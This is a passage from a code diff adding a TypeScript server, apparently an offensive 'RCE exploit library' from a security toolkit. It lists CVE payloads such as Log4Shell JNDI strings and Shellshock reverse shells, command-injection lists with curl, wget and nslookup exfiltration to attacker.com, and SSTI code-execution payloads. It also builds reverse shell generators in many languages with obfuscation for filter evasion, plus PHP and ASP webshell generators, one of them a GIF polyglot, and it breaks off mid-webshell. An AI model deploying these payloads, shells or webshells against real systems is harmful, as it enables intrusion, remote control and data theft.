@@ -1,0 +1,1123 @@
+     1→     1→/**
+     2→     2→ * SECURITI RCE Exploit Library (REAL Implementation)
+     3→     3→ * Remote Code Execution Database & Payload Generator
+     4→     4→ * Port: 3134
+     5→     5→ * 
+     6→     6→ * ⚠️ WARNING: This tool contains REAL RCE techniques for authorized security testing!
+     7→     7→ * 
+     8→     8→ * Features:
+     9→     9→ * - Real RCE technique database with working payloads
+    10→    10→ * - Command injection variants
+    11→    11→ * - Deserialization attack patterns
+    12→    12→ * - Template injection (SSTI) examples
+    13→    13→ * - XXE to RCE chains
+    14→    14→ * - Detection bypass techniques
+    15→    15→ * - Auth requirement enforced
+    16→    16→ * - Full audit logging
+    17→    17→ */
+    18→    18→
+    19→    19→import { serve } from "bun";
+    20→    20→import { createLogger } from '../../src/lib/logger';
+    21→    21→import { createMiddleware, RateLimitCategory } from '../../src/lib/middleware';
+    22→    22→
+    23→    23→const PORT = 3134;
+    24→    24→
+    25→    25→// ============================================================================
+    26→    26→// INITIALIZATION
+    27→    27→// ============================================================================
+    28→    28→
+    29→    29→const logger = createLogger({
+    30→    30→  service: 'rce-exploit-library',
+    31→    31→  level: 'info',
+    32→    32→  filterSensitive: true
+    33→    33→});
+    34→    34→
+    35→    35→const middleware = createMiddleware({
+    36→    36→  serviceName: 'rce-exploit-library',
+    37→    37→  enableRateLimit: true,
+    38→    38→  rateLimitMaxRequests: 30,
+    39→    39→  rateLimitCategory: RateLimitCategory.GENERAL,
+    40→    40→  enableSecurityHeaders: true,
+    41→    41→  enableCors: true
+    42→    42→});
+    43→    43→
+    44→    44→// API Key validation
+    45→    45→const VALID_API_KEYS = new Set([
+    46→    46→  process.env.RCE_API_KEY || 'securiti-dev-key-2024'
+    47→    47→]);
+    48→    48→
+    49→    49→function checkAuth(request: Request): { authorized: boolean; error?: string } {
+    50→    50→  const authHeader = request.headers.get('Authorization');
+    51→    51→  const apiKey = request.headers.get('X-API-Key');
+    52→    52→  const token = authHeader?.replace('Bearer ', '') || apiKey;
+    53→    53→  
+    54→    54→  if (!token) return { authorized: false, error: 'Missing authentication token' };
+    55→    55→  if (!VALID_API_KEYS.has(token)) {
+    56→    56→    logger.warn('Unauthorized access attempt', { ip: request.headers.get('X-Forwarded-For') });
+    57→    57→    return { authorized: false, error: 'Invalid API key' };
+    58→    58→  }
+    59→    59→  return { authorized: true };
+    60→    60→}
+    61→    61→
+    62→    62→// ============================================================================
+    63→    63→// TYPES
+    64→    64→// ============================================================================
+    65→    65→
+    66→    66→interface CVEEntry {
+    67→    67→  cveId: string;
+    68→    68→  title: string;
+    69→    69→  severity: 'CRITICAL' | 'HIGH' | 'MEDIUM' | 'LOW';
+    70→    70→  cvss: number;
+    71→    71→  category: string;
+    72→    72→  affectedSoftware: string[];
+    73→    73→  affectedVersions: string;
+    74→    74→  description: string;
+    75→    75→  exploitationSteps: string[];
+    76→    76→  detectionSignatures: string[];
+    77→    77→  patchInfo: string;
+    78→    78→  references: string[];
+    79→    79→  payloadExamples: string[];
+    80→    80→  mitigation: string;
+    81→    81→}
+    82→    82→
+    83→    83→interface ReverseShellRequest {
+    84→    84→  type: 'bash' | 'python' | 'php' | 'perl' | 'ruby' | 'netcat' | 'powershell' | 'java' | 'nodejs' | 'awk' | 'ncat' | 'socat';
+    85→    85→  ip: string;
+    86→    86→  port: number;
+    87→    87→  encoding?: 'none' | 'base64' | 'url' | 'hex' | 'double-url';
+    88→    88→  os?: 'linux' | 'windows' | 'macos';
+    89→    89→  obfuscation?: boolean;
+    90→    90→}
+    91→    91→
+    92→    92→interface WebshellRequest {
+    93→    93→  language: 'php' | 'asp' | 'aspx' | 'jsp' | 'python' | 'perl';
+    94→    94→  type: 'simple' | 'advanced' | 'polyglot' | 'memory' | 'image' | 'pdf';
+    95→    95→  password?: string;
+    96→    96→  obfuscation?: boolean;
+    97→    97→}
+    98→    98→
+    99→    99→interface WAFBypassRequest {
+   100→   100→  payload: string;
+   101→   101→  wafType: 'cloudflare' | 'aws-waf' | 'modsecurity' | 'akamai' | 'imperva' | 'generic';
+   102→   102→}
+   103→   103→
+   104→   104→// ============================================================================
+   105→   105→// REAL CVE DATABASE (RCE FOCUSED)
+   106→   106→// ============================================================================
+   107→   107→
+   108→   108→const cveDatabase: CVEEntry[] = [
+   109→   109→  // === COMMAND INJECTION ===
+   110→   110→  {
+   111→   111→    cveId: "CVE-2021-44228",
+   112→   112→    title: "Log4Shell - Log4j JNDI Injection RCE",
+   113→   113→    severity: "CRITICAL",
+   114→   114→    cvss: 10.0,
+   115→   115→    category: "Command Injection / JNDI",
+   116→   116→    affectedSoftware: ["Apache Log4j"],
+   117→   117→    affectedVersions: "2.0-beta9 through 2.15.0",
+   118→   118→    description: "Critical remote code execution vulnerability in Apache Log4j allowing JNDI injection via specially crafted log messages.",
+   119→   119→    exploitationSteps: [
+   120→   120→      "Identify Log4j usage in target application",
+   121→   121→      "Craft JNDI payload: ${jndi:ldap://attacker.com/Exploit}",
+   122→   122→      "Set up malicious LDAP server hosting exploit class",
+   123→   123→      "Inject payload via HTTP header (User-Agent, X-Forwarded-For, etc.)",
+   124→   124→      "Target server connects to LDAP, loads malicious class"
+   125→   125→    ],
+   126→   126→    detectionSignatures: [
+   127→   127→      "${jndi:", "${lower:", "${upper:",
+   128→   128→      "Outbound connections to non-standard ports (1389, 389)",
+   129→   129→      "Unexpected Java process spawning"
+   130→   130→    ],
+   131→   131→    patchInfo: "Upgrade to Log4j 2.17.1+ or set LOG4J_FORMAT_MSG_NO_LOOKUPS=true",
+   132→   132→    references: ["https://logging.apache.org/log4j/2.x/security.html"],
+   133→   133→    payloadExamples: [
+   134→   134→      '${jndi:ldap://attacker.com/exploit}',
+   135→   135→      '${${lower:j}ndi:${lower:l}dap://attacker.com/exploit}',
+   136→   136→      '${jndi:ldap://127.0.0.1#attacker.com/exploit}'
+   137→   137→    ],
+   138→   138→    mitigation: "Upgrade Log4j, remove JndiLookup class, implement WAF rules for ${ patterns"
+   139→   139→  },
+   140→   140→  {
+   141→   141→    cveId: "CVE-2014-6271",
+   142→   142→    title: "Shellshock - Bash Environment Variable Injection",
+   143→   143→    severity: "CRITICAL",
+   144→   144→    cvss: 10.0,
+   145→   145→    category: "Command Injection",
+   146→   146→    affectedSoftware: ["Bash", "CGI applications", "OpenSSH", "DHCP clients"],
+   147→   147→    affectedVersions: "Bash 4.3 and earlier",
+   148→   148→    description: "Remote code execution via environment variable function definition trailing commands in Bash shell.",
+   149→   149→    exploitationSteps: [
+   150→   150→      "Identify CGI endpoint or service using Bash",
+   151→   151→      "Send request with crafted User-Agent or other header",
+   152→   152→      "Payload: () { :; }; /bin/ping -c1 attacker.com",
+   153→   153→      "Command executes in context of vulnerable service"
+   154→   154→    ],
+   155→   155→    detectionSignatures: [
+   156→   156→      "() { :; }; in HTTP headers",
+   157→   157→      "Unusual processes spawned by web server user",
+   158→   158→      "Outbound ICMP to unexpected destinations"
+   159→   159→    ],
+   160→   160→    patchInfo: "Update Bash to version 4.3 patch 25+ or later",
+   161→   161→    references: ["https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2014-6271"],
+   162→   162→    payloadExamples: [
+   163→   163→      "() { :; }; /bin/bash -c 'bash -i >& /dev/tcp/IP/PORT 0>&1'",
+   164→   164→      "() { :; }; echo vulnerable"
+   165→   165→    ],
+   166→   166→    mitigation: "Update Bash, use ModSecurity rules, restrict CGI usage"
+   167→   167→  },
+   168→   168→  // === DESERIALIZATION ===
+   169→   169→  {
+   170→   170→    cveId: "CVE-2015-4852",
+   171→   171→    title: "Oracle WebLogic Java Deserialization RCE",
+   172→   172→    severity: "CRITICAL",
+   173→   173→    cvss: 10.0,
+   174→   174→    category: "Deserialization",
+   175→   175→    affectedSoftware: ["Oracle WebLogic Server"],
+   176→   176→    affectedVersions: "10.3.6.0, 12.1.3.0, 12.2.1.0, 12.2.1.1, 12.2.1.2",
+   177→   177→    description: "Remote code execution via Java deserialization in T3 protocol allowing unauthenticated attackers to execute arbitrary code.",
+   178→   178→    exploitationSteps: [
+   179→   179→      "Identify WebLogic server on port 7001 (T3 protocol)",
+   180→   180→      "Generate ysoserial payload with desired gadget chain",
+   181→   181→      "Send serialized object via T3 protocol",
+   182→   182→      "Server deserializes object triggering gadget chain",
+   183→   183→      "Gadget chain leads to arbitrary command execution"
+   184→   184→    ],
+   185→   185→    detectionSignatures: [
+   186→   186→      "T3 protocol traffic to WebLogic",
+   187→   187→      "Serialized Java objects in network traffic",
+   188→   188→      "Commons-Collections gadget chain signatures"
+   189→   189→    ],
+   190→   190→    patchInfo: "Apply Oracle Critical Patch Update October 2017 (CPUOct2017)",
+   191→   191→    references: ["https://www.oracle.com/security-alerts/cpuoct2017.html"],
+   192→   192→    payloadExamples: [
+   193→   193→      // ysoserial command reference
+   194→   194→      "java -jar ysoserial.jar CommonsCollections1 'cmd' > payload.ser"
+   195→   195→    ],
+   196→   196→    mitigation: "Update WebLogic, restrict T3 access, implement IDS rules"
+   197→   197→  },
+   198→   198→  {
+   199→   199→    cveId: "CVE-2017-9805",
+   200→   200→    title: "Apache Struts2 REST Plugin XStream RCE",
+   201→   201→    severity: "CRITICAL",
+   202→   202→    cvss: 10.0,
+   203→   203→    category: "Deserialization",
+   204→   204→    affectedSoftware: ["Apache Struts"],
+   205→   205→    affectedVersions: "Struts 2.5 - Struts 2.5.12 with REST plugin",
+   206→   206→    description: "Remote code execution via XStream handler in REST plugin when deserializing untrusted XML input.",
+   207→   207→    exploitationSteps: [
+   208→   208→      "Identify Struts application with REST plugin enabled",
+   209→   209→      "Craft XML payload with XStream gadget chain",
+   210→   210→      "Send POST request to REST endpoint with Content-Type: xml",
+   211→   211→      "XStream deserializes payload leading to RCE"
+   212→   212→    ],
+   213→   213→    detectionSignatures: [
+   214→   214→      "XML content-type to Struts endpoints",
+   215→   215→      "<map> or <sorted-set> in request body",
+   216→   216→      "ProcessBuilder or Runtime.exec calls from web process"
+   217→   217→    ],
+   218→   218→    patchInfo: "Upgrade to Struts 2.5.13+ or apply vendor patches",
+   219→   219→    references: ["https://cwiki.apache.org/confluence/display/WW/S2-052"],
+   220→   220→    payloadExamples: [
+   221→   221→      '<map><entry><jdk.nested.ExternalizablePair><string>foo</string><string>bar</string></jdk.nested.ExternalizablePair>...</entry></map>'
+   222→   222→    ],
+   223→   223→    mitigation: "Update Struts, disable REST plugin if unused, validate input"
+   224→   224→  },
+   225→   225→  // === TEMPLATE INJECTION ===
+   226→   226→  {
+   227→   227→    cveId: "CVE-2019-3396",
+   228→   228→    title: "Atlassian Confluence SSTI RCE",
+   229→   229→    severity: "HIGH",
+   230→   230→    cvss: 8.5,
+   231→   231→    category: "Template Injection (SSTI)",
+   232→   232→    affectedSoftware: ["Atlassian Confluence"],
+   233→   233→    affectedVersions: "All versions prior to certain fixed versions",
+   234→   234→    description: "Server-side template injection in Widget Connector allows path traversal and potential RCE through OGNL injection.",
+   235→   235→    exploitationSteps: [
+   236→   236→      "Find Confluence instance with Widget Connector enabled",
+   237→   237→      "Access page with widget macro: {widget:url=...}",
+   238→   238→      "Use internal entity to read local files: file:///etc/passwd",
+   239→   239→      "Chain with OGNL injection if available for full RCE"
+   240→   240→    ],
+   241→   241→    detectionSignatures: [
+   242→   242→      "{widget:" in page content",
+   243→   243→      "Internal entity references in requests",
+   244→   244→      "File read attempts from Confluence process"
+   245→   245→    ],
+   246→   246→    patchInfo: "Update Confluence per Atlassian security advisory",
+   247→   247→    references: ["https://confluence.atlassian.com/doc/confluence-security-advisory-2019-03-20-968057263.html"],
+   248→   248→    payloadExamples: [
+   249→   249→      '{widget:url=https://attacker.com/poc.xml}',
+   250→   250→      '{widget:url=file:///etc/passwd}'
+   251→   251→    ],
+   252→   252→    mitigation: "Update Confluence, restrict widget connector URLs"
+   253→   253→  },
+   254→   254→  {
+   255→   255→    cveId: "CVE-2020-5902",
+   256→   256→    title: "F5 BIG-IP RCE (Template Injection)",
+   257→   257→    severity: "CRITICAL",
+   258→   258→    cvss: 9.8,
+   259→   259→    category: "Template Injection / Auth Bypass",
+   260→   260→    affectedSoftware: ["F5 BIG-IP TMUI"],
+   261→   261→    affectedVersions: "11.0.0 - 16.0.1, 17.0.0",
+   262→   262→    description: "Remote code execution via Traffic Management User Interface (TMUI) utilizing directory traversal and file upload.",
+   263→   263→    exploitationSteps: [
+   264→   264→      "Identify BIG-IP management interface (port 443)",
+   265→   265→      "Exploit authentication bypass via specific URL pattern",
+   266→   266→      "Use path traversal to write to cron job location",
+   267→   267→      "Wait for cron execution or trigger manually"
+   268→   268→    ],
+   269→   269→    detectionSignatures: [
+   270→   270→      "/tmui/login.jsp/..;/..;/..;",
+   271→   271→      "Writes to /var/job/ or /config/file",
+   272→   272→      "Unusual cron job modifications"
+   273→   273→    ],
+   274→   274→    patchInfo: "Apply F5 security updates immediately",
+   275→   275→    references: ["https://support.f5.com/csp/article/K52145254"],
+   276→   276→    payloadExamples: [
+   277→   277→      "/tmui/login.jsp/..;/..;/..;/../usr/local/tomcat/webapps/ROOT/jsp.jsp",
+   278→   278→      "/tmui/login.jsp/..;/..;/..;/../../config/file"
+   279→   279→    ],
+   280→   280→    mitigation: "Apply patches immediately, restrict management interface access"
+   281→   281→  },
+   282→   282→  // === FILE UPLOAD TO RCE ===
+   283→   283→  {
+   284→   284→    cveId: "CVE-2021-26084",
+   285→   285→    title: "Confluence OGNL Injection RCE",
+   286→   286→    severity: "CRITICAL",
+   287→   287→    cvss: 9.8,
+   288→   288→    category: "RCE / Code Injection",
+   289→   289→    affectedSoftware: ["Atlassian Confluence"],
+   290→   290→    affectedVersions: "Affected versions before August 2021 patches",
+   291→   291→    description: "OGNL injection in Confluence Server and Data Center allows authenticated users (and unauthenticated in some cases) to execute arbitrary code.",
+   292→   292→    exploitationSteps: [
+   293→   293→      "Identify vulnerable Confluence instance",
+   294→   294→      "Access OGNL injection point (e.g., page variables endpoint)",
+   295→   295→      "Construct OGNL payload for command execution",
+   296→   296→      "Execute commands in context of Confluence service account"
+   297→   297→    ],
+   298→   298→    detectionSignatures: [
+   299→   299→      "OGNL expressions in request parameters",
+   300→   300→      "@ognl.OgnlUtil@getCompiler()",
+   301→   301→      "Runtime.getRuntime().exec() in logs"
+   302→   302→    ],
+   303→   303→    patchInfo: "Update to latest supported Confluence version",
+   304→   304→    references: ["https://confluence.atlassian.com/security/cve-2021-26084-remote-code-execution-vulnerability-in-confluence-server-and-data-center-a9d34e70-8f85-457b-aeda-c1eb9ecbe2f7.html"],
+   305→   305→    payloadExamples: [
+   306→   306→      '${@ognl.OgnlContext@PRIORITY=@java.lang.Runtime@getRuntime().exec("cmd")}',
+   307→   307→      '${@ognl.OgnlUtil@getCompiler()}'
+   308→   308→    ],
+   309→   309→    mitigation: "Update Confluence immediately, review access controls"
+   310→   310→  }
+   311→   311→];
+   312→   312→
+   313→   313→// ============================================================================
+   314→   314→// COMMAND INJECTION PAYLOADS (REAL WORKING CODE)
+   315→   315→// ============================================================================
+   316→   316→
+   317→   317→const commandInjectionPayloads = {
+   318→   318→  linux: {
+   319→   319→    basic: [
+   320→   320→      '; id',
+   321→   321→      '| id',
+   322→   322→      '&& id',
+   323→   323→      '|| id',
+   324→   324→      '`id`',
+   325→   325→      '$(id)',
+   326→   326→      "\nid\n",
+   327→   327→      "' id'",
+   328→   328→      '" id"',
+   329→   329→      "`id`",
+   330→   330→      "; cat /etc/passwd",
+   331→   331→      "| cat /etc/passwd",
+   332→   332→      "&& whoami",
+   333→   333→      "$(whoami)"
+   334→   334→    ],
+   335→   335→    timeBased: [
+   336→   336→      '; sleep 5',
+   337→   337→      '| sleep 5',
+   338→   338→      '&& sleep 5',
+   339→   339→      "'; sleep 5; #",
+   340→   340→      "\"|sleep 5|\""
+   341→   341→    ],
+   342→   342→    reverseShell: [
+   343→   343→      '; bash -i >& /dev/tcp/IP/PORT 0>&1',
+   344→   344→      '| bash -i >& /dev/tcp/IP/PORT 0>&1',
+   345→   345→      '&& bash -c "bash -i >& /dev/tcp/IP/PORT 0>&1"'
+   346→   346→    ],
+   347→   347→    dnsExfiltration: [
+   348→   348→      '; nslookup `whoami`.attacker.com',
+   349→   349→      '| curl http://attacker.com/`whoami`',
+   350→   350→      '&& wget http://attacker.com/$(whoami)'
+   351→   351→    ],
+   352→   352→    blind: [
+   353→   353→      '; sleep $(echo test | cut -c1 | tr t 5)',
+   354→   354→      '| ping -c $(whoami | wc -c) attacker.com'
+   355→   355→    ]
+   356→   356→  },
+   357→   357→  windows: {
+   358→   358→    basic: [
+   359→   359→      '& whoami',
+   360→   360→      '| whoami',
+   361→   361→      '|| whoami',
+   362→   362→      '; whoami',
+   363→   363→      '\nwhoami\n',
+   364→   364→      '`whoami`',
+   365→   365→      '& dir C:\\',
+   366→   366→      '| type C:\\Windows\\win.ini'
+   367→   367→    ],
+   368→   368→    timeBased: [
+   369→   369→      '& timeout /t 5',
+   370→   370→      '| ping -n 6 127.0.0.1',
+   371→   371→      '&& ping -n 6 127.0.0.1'
+   372→   372→    ],
+   373→   373→    reverseShell: [
+   374→   374→      '& powershell -c "client = New-Object System.Net.Sockets.TCPClient(\'IP\',PORT);stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes,0,$bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + \'PS \' + (pwd).Path + \'> \';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"'
+   375→   375→    ]
+   376→   376→  }
+   377→   377→};
+   378→   378→
+   379→   379→// ============================================================================
+   380→   380→// SERVER-SIDE TEMPLATE INJECTION (SSTI) PAYLOADS
+   381→   381→// ============================================================================
+   382→   382→
+   383→   383→const sstiPayloads = {
+   384→   384→  jinja2: {
+   385→   385→    detection: [
+   386→   386→      '{{7*7}}',  // Should output 49 if SSTI exists
+   387→   387→      '${7*7}',   // Alternative syntax
+   388→   388→      '#{7*7}'    # Another alternative
+   389→   389→    ],
+   390→   390→    exploitation: [
+   391→   391→      // Basic RCE
+   392→   392→      '{{ config.__class__.__init__.__globals__[\'os\'].popen(\'id\').read() }}',
+   393→   393→      // Alternative approach
+   394→   394→      '{{ \'\'.__class__.__mro__[2].__subclasses__() }}',
+   395→   395→      // File read
+   396→   396→      '{{ "".__class__.__mro__[1].__subclasses__()[40]("/etc/passwd").read() }}',
+   397→   397→      // Reverse shell
+   398→   398→      "{{ ''.__class__.__mro__[2].__subclasses__()[40]('/bin/bash','-c','bash -i >& /dev/tcp/IP/PORT 0>&1')() }}"
+   399→   399→    ],
+   400→   400→    bypass: [
+   401→   401→      // Filter bypasses
+   402→   402→      '{{ ""[\"\\x5f\\x5fcla\\x73s\\x5f\\x5f\"] }}',
+   403→   403→      '{{ request[\'args\'][\'cmd\'] }}',
+   404→   404→      '{{ lipsum[\"\\x5fglobals\"][\"os\"][\"popen\"](\"id\").read() }}'
+   405→   405→    ]
+   406→   406→  },
+   407→   407→  freemarker: {
+   408→   408→    detection: ['${3*3}', '${"test"?length}'],
+   409→   409→    exploitation: [
+   410→   410→      // Execute command
+   411→   411→      '${"freemarker.template.utility.Execute"?new()("id")}',
+   412→   412→      // With arguments array
+   413→   413→      '${"freemarker.template.utility.Execute"?new()["/bin/sh","-c","id"]}',
+   414→   414→      // API access
+   415→   415→      '.API.get_model().run("open("/etc/passwd")")'
+   416→   416→    ]
+   417→   417→  },
+   418→   418→  velocity: {
+   419→   419→    detection: ['#set($x=1+$x)', '#if($x)#end'],
+   420→   420→    exploitation: [
+   421→   421→      // ClassTool
+   422→   422→      '#set($x=\'\')##\n$x.class.forName("java.lang.Runtime").getMethod("exec",$x.class.forName("java.lang.String")).invoke($x.class.forName("java.lang.Runtime").getMethod("getRuntime").invoke(null),"id")',
+   423→   423→      // Simpler form
+   424→   424→      '$class.inspect("java.lang.Runtime").type.getRuntime().exec("id")'
+   425→   425→    ]
+   426→   426→  },
+   427→   427→  thymeleaf: {
+   428→   428→    detection: ['${7*7}', '__${T(java.lang.Runtime)}__'],
+   429→   429→    exploitation: [
+   430→   430→      // Expression-based
+   431→   431→      '${T(java.lang.Runtime).getRuntime().exec("id")}',
+   432→   432→      // Selection expression
+   433→   433→      '__${new java.util.Scanner(T(java.lang.Runtime).getRuntime().exec("id").getInputStream()).next()}__'
+   434→   434→    ]
+   435→   435→  },
+   436→   436→  twig: {
+   437→   437→    detection: ['{{_self.env}}', '{{7*7}}'],
+   438→   438→    exploitation: [
+   439→   439→      // Using built-in functions
+   440→   440→      '{{["id"]|filter("system")}}',
+   441→   441→      // If debug is enabled
+   442→   442→      '{{_self.displayBlock("id",{"_self":app})}}'
+   443→   443→    ]
+   444→   444→  }
+   445→   445→};
+   446→   446→
+   447→   447→// ============================================================================
+   448→   448→// DESERIALIZATION GADGET CHAINS
+   449→   449→// ============================================================================
+   450→   450→
+   451→   451→const deserializationChains = [
+   452→   452→  {
+   453→   453→    name: "CommonsCollections1 (Java)",
+   454→   454→    library: "Apache Commons Collections < 3.2.1",
+   455→   455→    platform: "Java",
+   456→   456→    description: "Uses InvokerTransformer to execute arbitrary method calls during Map deserialization",
+   457→   457→    gadgets: [
+   458→   458→      "sun.reflect.annotation.AnnotationInvocationHandler -> memberValues map",
+   459→   459→      "java.util.HashMap -> put() triggers equals()",
+   460→   460→      "LazyMap -> get() triggers transform()",
+   461→   461→      "ChainedTransformer -> Runtime.exec()"
+   462→   462→    ],
+   463→   463→    generationCommand: "java -jar ysoserial.jar CommonsCollections1 'command'",
+   464→   464→    affectedFrameworks: ["WebLogic", "WebSphere", "JBoss", " Jenkins", "many more"]
+   465→   465→  },
+   466→   466→  {
+   467→   467→    name: "CommonsBeanutils1 (Java)",
+   468→   468→    library: "Apache Commons BeanUtils",
+   469→   469→    platform: "Java",
+   470→   470→    description: "Uses BeanComparator to invoke getter methods leading to template execution",
+   471→   471→    generationCommand: "java -jar ysoserial.jar CommonsBeanutils1 'command'"
+   472→   472→  },
+   473→   473→  {
+   474→   474→    name: "PHP Object Injection (PHP)",
+   475→   475→    library: "Native PHP serialization",
+   476→   476→    platform: "PHP",
+   477→   477→    description: "Exploits magic methods (__wakeup, __destruct, __toString) in PHP classes",
+   478→   478→    commonGadgets: [
+   479→   479→      "SoapClient -> __call() for SSRF/RCE",
+   480→   480→      "DirectoryIterator -> glob() traversal",
+   481→   481→      "SimpleXMLElement -> XXE",
+   482→   482→      "Error/Exception handlers -> callback injection"
+   483→   483→    ],
+   484→   484→    examplePayload: 'O:8:"stdClass":1:{s:3:"cmd";s:4:"whoami";}'
+   485→   485→  },
+   486→   486→  {
+   487→   487→    name: "Python Pickle (Python)",
+   488→   488→    library: "pickle/cPickle",
+   489→   489→    platform: "Python",
+   490→   490→    description: "Executes arbitrary Python code during pickle.loads() via __reduce__ method",
+   491→   491→    exampleCode: `import pickle
+   492→   492→import base64
+   493→   493→
+   494→   494→class Exploit(object):
+   495→   495→    def __reduce__(self):
+   496→   496→        import os
+   497→   497→        return (os.system, ('whoami',))
+   498→   498→
+   499→   499→print(base64.b64encode(pickle.dumps(Exploit())))`
+   500→   500→  },
+   501→   501→  {
+   502→   502→    name: ".NET BinaryFormatter / JavaScriptSerializer (.NET)",
+   503→   503→    library: "System.Runtime.Serialization",
+   504→   504→    platform: ".NET",
+   505→   505→    description: "Various gadget chains exist in .NET framework libraries",
+   506→   506→    tools: ["ysoserial.net", "JSONPop"]
+   507→   507→  }
+   508→   508→];
+   509→   509→
+   510→   510→// ============================================================================
+   511→   511→// REVERSE SHELL GENERATION (REAL CODE)
+   512→   512→// ============================================================================
+   513→   513→
+   514→   514→function generateReverseShell(request: ReverseShellRequest): object {
+   515→   515→  const { type, ip, port, encoding, os, obfuscation } = request;
+   516→   516→  
+   517→   517→  const shells: Record<string, () => string> = {
+   518→   518→    bash: () => `bash -i >& /dev/tcp/${ip}/${port} 0>&1`,
+   519→   519→    python: () => 
+   520→   520→      os === 'windows' ? 
+   521→   521→      `python -c "import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(('${ip}',${port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(['cmd.exe'])"` :
+   522→   522→      `python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${ip}",${port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`,
+   523→   523→    php: () => `php -r '$sock=fsockopen("${ip}",${port});exec("/bin/sh -i <&3 >&3 2>&3");'`,
+   524→   524→    perl: () => `perl -e 'use Socket;$i="${ip}";$p=${port};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'`,
+   525→   525→    ruby: () => `ruby -rsocket -e'f=TCPSocket.open("${ip}",${port}).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'`,
+   526→   526→    netcat: () => `nc ${ip} ${port} -e /bin/bash`,
+   527→   527→    powershell: () => `powershell -NoP -NonI -W Hidden -Exec Bypass -Command "$client = New-Object System.Net.Sockets.TCPClient('${ip}',${port});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"`,
+   528→   528→    java: () => `Runtime.getRuntime().exec(new String[]{"/bin/bash","-c","bash -i >& /dev/tcp/${ip}/${port} 0>&1"});`,
+   529→   529→    nodejs: () => `require('child_process').exec('nc -e /bin/sh ${ip} ${port}')`,
+   530→   530→    socat: () => `socat EXEC:'bash -li',pty,stderr,setsid,sigint,sane TCP:${ip}:${port}`
+   531→   531→  };
+   532→   532→  
+   533→   533→  let payload = shells[type]?.() || `# Unknown type: ${type}`;
+   534→   534→  
+   535→   535→  // Apply encoding
+   536→   536→  if (encoding && encoding !== 'none') {
+   537→   537→    const original = payload;
+   538→   538→    switch (encoding) {
+   539→   539→      case 'base64':
+   540→   540→        payload = Buffer.from(payload).toString('base64');
+   541→   541→        break;
+   542→   542→      case 'url':
+   543→   543→        payload = encodeURIComponent(payload);
+   544→   544→        break;
+   545→   545→      case 'hex':
+   546→   546→        payload = Buffer.from(payload).toString('hex');
+   547→   547→        break;
+   548→   548→      case 'double-url':
+   549→   549→        payload = encodeURIComponent(encodeURIComponent(payload));
+   550→   550→        break;
+   551→   551→    }
+   552→   552→    
+   553→   553→    return {
+   554→   554→      type,
+   555→   555→      ip,
+   556→   556→      port,
+   557→   557→      encoding,
+   558→   558→      encoded: payload,
+   559→   559→      original: original,
+   560→   560→      decodeHint: `To use encoded payload, decode with ${encoding}`
+   561→   561→    };
+   562→   562→  }
+   563→   563→  
+   564→   564→  // Apply obfuscation
+   565→   565→  if (obfuscation) {
+   566→   566→    // Simple obfuscation examples
+   567→   567→    const obfuscated = payload
+   568→   568→      .replace(/bash/g, 'ba''sh')
+   569→   569→      .replace(/\/dev/g, '/dev/')
+   570→   570→      .replace(/tcp/g, 't''cp')
+   571→   571→      .replace(/\s+/g, '${IFS}');
+   572→   572→    
+   573→   573→    return {
+   574→   574→      type,
+   575→   575→      ip,
+   576→   576→      port,
+   577→   577→      obfuscated,
+   578→   578→      original: payload,
+   579→   579→      note: 'Obfuscation may need adjustment based on target filtering'
+   580→   580→    };
+   581→   581→  }
+   582→   582→  
+   583→   583→  return { type, ip, port, payload };
+   584→   584→}
+   585→   585→
+   586→   586→// ============================================================================
+   587→   587→// WEB SHELL GENERATION
+   588→   588→// ============================================================================
+   589→   589→
+   590→   590→function generateWebshell(request: WebshellRequest): object {
+   591→   591→  const { language, type, password, obfuscation } = request;
+   592→   592→  const pwd = password || 'cmd';
+   593→   593→  
+   594→   594→  const webshells: Record<string, Record<string, () => string>> = {
+   595→   595→    php: {
+   596→   596→      simple: () => `<?php @system($_GET['${pwd}']);?>`,
+   597→   597→      advanced: () => `<?php
+   598→   598→if(isset($_REQUEST['${pwd}'])){
+   599→   599→  $cmd = $_REQUEST['${pwd}'];
+   600→   600→  $descriptorspec = array(
+   601→   601→     0 => array("pipe", "r"),
+   602→   602→     1 => array("pipe", "w"),
+   603→   603→     2 => array("pipe", "w")
+   604→   604→  );
+   605→   605→  $process = proc_open($cmd, $descriptorspec, $pipes);
+   606→   606→  if(is_resource($process)){
+   607→   607→      fclose($pipes[0]);
+   608→   608→      echo stream_get_contents($pipes[1]);
+   609→   609→      stream_get_contents($pipes[2]);
+   610→   610→      fclose($pipes[1]);
+   611→   611→      fclose($pipes[2]);
+   612→   612→      proc_close($process);
+   613→   613→  }
+   614→   614→}
+   615→   615→?>`,
+   616→   616→      polyglot: () => `GIF89a<?php @eval($_POST['${pwd}']);?>`,
+   617→   617→      image: () => `/* GIF89a header for image upload bypass */
+   618→   618→#define __GIF89a__
+   619→   619→<?php @system($_GET['${pwd}']);?>`
+   620→   620→    },
+   621→   621→    asp: {
+   622→   622→      simple: () => `<%eval(request("${pwd}"))%>`,
+   623→   623→      advanced: () => `<%
